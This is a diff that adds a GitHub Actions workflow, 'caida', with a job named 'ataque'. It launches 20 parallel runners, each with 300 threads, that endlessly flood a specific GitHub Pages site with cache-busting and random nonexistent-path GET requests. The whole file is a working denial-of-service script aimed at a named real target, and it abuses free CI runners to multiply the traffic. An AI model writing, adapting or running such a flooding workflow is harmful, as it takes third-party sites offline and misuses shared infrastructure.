@@ -1,0 +1,50 @@
+name: caida
+on: workflow_dispatch
+
+jobs:
+  ataque:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        run: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
+    steps:
+      - name: Instalar
+        run: pip install requests
+      - name: Machacar
+        run: |
+          cat > f.py <<'PY'
+          import random, string, threading, requests
+
+          BASE = "https://pronos-pollazos-tipster.github.io/PBCT/"
+          RUTAS = ["index.html", "app.html", "app.js", "entrada.js", "web.js",
+                   "estilo.css", "config.js", "icono.png", "icono-512.png", "manifest.json"]
+          HILOS = 300
+          n = [0]
+          lock = threading.Lock()
+
+          def currar():
+              s = requests.Session()
+              h = {"Cache-Control": "no-cache", "Pragma": "no-cache"}
+              while True:
+                  if random.random() < 0.2:
+                      ruta = "noexiste-" + "".join(random.choices(string.ascii_lowercase, k=6))
+                  else:
+                      ruta = random.choice(RUTAS)
+                  b = "".join(random.choices(string.ascii_lowercase + string.digits, k=12))
+                  try:
+                      r = s.get(f"{BASE}{ruta}?v={b}", headers=h, timeout=15)
+                      with lock:
+                          n[0] += 1
+                          if n[0] % 500 == 0:
+                              print(f"{n[0]} | {r.status_code}", flush=True)
+                  except Exception:
+                      pass
+
+          for _ in range(HILOS):
+              threading.Thread(target=currar, daemon=True).start()
+          threading.Event().wait()
+          PY
+          python3 f.py
